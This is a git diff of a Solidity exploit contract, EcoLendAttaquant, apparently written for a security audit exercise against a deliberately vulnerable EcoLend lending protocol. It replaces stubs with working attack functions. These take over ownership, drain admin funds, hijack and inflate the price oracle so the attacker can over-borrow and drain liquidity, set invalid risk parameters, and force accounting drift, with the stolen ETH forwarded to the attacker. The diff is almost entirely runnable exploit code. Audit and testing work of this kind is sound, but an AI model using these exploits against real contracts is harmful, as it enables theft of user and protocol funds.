@@ -3,6 +3,11 @@ pragma solidity 0.8.20;
 
 import { IEcoLend } from "../interfaces/IEcoLend.sol";
 
+/// @notice Minimal interface for MaliciousOracle used in F-02 price inflation attacks.
+interface IMaliciousOracle {
+    function setPrice(uint256 newPrice) external;
+}
+
 /// @title  EcoLendAttaquant — Shared Exploit Contract (Step 2 & Step 4)
 /// @notice Implements one reproducible attack entry point per audit finding (F-01 through F-08).
 ///         Designed to target any IEcoLend instance (EcoLend_vulnerable.sol in Step 2 and
@@ -16,6 +21,8 @@ contract EcoLendAttaquant {
 
     error NotImplemented();
     error OnlyAttacker();
+    error EthForwardFailed();
+    error DirectEthFailed();
 
     modifier onlyAttacker() {
         if (msg.sender != ATTACKER) revert OnlyAttacker();
@@ -33,74 +40,58 @@ contract EcoLendAttaquant {
 
     /// @notice [F-01] Hijacks protocol ownership via unprotected transfererPropriete().
     function attackF01_takeOwnership() external onlyAttacker {
-        // TODO [Rami]: implement F-01 ownership takeover
-        revert NotImplemented();
+        TARGET.transfererPropriete(ATTACKER);
     }
 
-    /// @notice [F-01] Drains protocol ETH via unprotected retirerFondsAdmin().
-    function attackF01_drainAdminFunds(
-        uint256 /* amount */
-    )
-        external
-        onlyAttacker
-    {
-        // TODO [Rami]: implement F-01 emergency fund drain
-        revert NotImplemented();
+    /// @notice [F-01] Drains protocol ETH via unprotected retirerFondsAdmin() and forwards it to ATTACKER.
+    function attackF01_drainAdminFunds(uint256 amount) external onlyAttacker {
+        TARGET.retirerFondsAdmin(amount);
+        _forwardAllEthToAttacker();
     }
 
     /// @notice [F-01] Replaces the price oracle via unprotected modifierOracle().
-    function attackF01_hijackOracle(
-        address /* maliciousOracle */
-    )
-        external
-        onlyAttacker
-    {
-        // TODO [Rami]: implement F-01 oracle hijack
-        revert NotImplemented();
+    function attackF01_hijackOracle(address maliciousOracle) external onlyAttacker {
+        TARGET.modifierOracle(maliciousOracle);
     }
 
-    /// @notice [F-02] Inflates oracle price to over-borrow and drain protocol liquidity.
-    function attackF02_inflateOracleAndDrain(
-        address, /* maliciousOracle */
-        uint256, /* fakePrice */
-        uint256 /* borrowAmount */
-    )
+    /// @notice [F-02] Points EcoLend at a malicious oracle, inflates ETH price, deposits minimal
+    ///         collateral, borrows up to protocol liquidity, and forwards stolen ETH to ATTACKER.
+    function attackF02_inflateOracleAndDrain(address maliciousOracle, uint256 fakePrice, uint256 borrowAmount)
         external
         payable
         onlyAttacker
     {
-        // TODO [Rami]: implement F-02 oracle manipulation drain
-        revert NotImplemented();
+        TARGET.modifierOracle(maliciousOracle);
+        IMaliciousOracle(maliciousOracle).setPrice(fakePrice);
+        TARGET.deposerGarantie{ value: msg.value }();
+        TARGET.emprunter(borrowAmount);
+        _forwardAllEthToAttacker();
     }
 
     /// @notice [F-03] Front-runs post-deployment oracle initialization when oraclePrix == address(0).
-    function attackF03_frontRunOracleInit(
-        address /* maliciousOracle */
-    )
-        external
-        onlyAttacker
-    {
-        // TODO [Rami]: implement F-03 uninitialized oracle front-run
-        revert NotImplemented();
+    function attackF03_frontRunOracleInit(address maliciousOracle) external onlyAttacker {
+        TARGET.modifierOracle(maliciousOracle);
     }
 
     /// @notice [F-06] Sets out-of-bounds / inverted risk parameters to break solvency or DoS withdrawals.
-    function attackF06_setInvalidParameters(
-        uint256, /* newSeuil */
-        uint256, /* newRatio */
-        uint256 /* newTaux */
-    )
-        external
-        onlyAttacker
-    {
-        // TODO [Rami]: implement F-06 parameter bounds abuse
-        revert NotImplemented();
+    function attackF06_setInvalidParameters(uint256 newSeuil, uint256 newRatio, uint256 newTaux) external onlyAttacker {
+        TARGET.modifierSeuilLiquidation(newSeuil);
+        TARGET.modifierRatioEmprunt(newRatio);
+        TARGET.modifierTauxInteret(newTaux);
     }
 
     /// @notice [F-08] Sends raw ETH directly to target's receive() to create unaccounted accounting drift.
     function attackF08_sendDirectEth() external payable onlyAttacker {
-        // TODO [Rami]: implement F-08 direct ETH accounting drift
-        revert NotImplemented();
+        (bool ok,) = payable(address(TARGET)).call{ value: msg.value }("");
+        if (!ok) revert DirectEthFailed();
+    }
+
+    function _forwardAllEthToAttacker() internal {
+        uint256 bal = address(this).balance;
+        if (bal > 0) {
+            (bool ok,) = payable(ATTACKER).call{ value: bal }("");
+            if (!ok) revert EthForwardFailed();
+        }
     }
 
     // =========================================================================
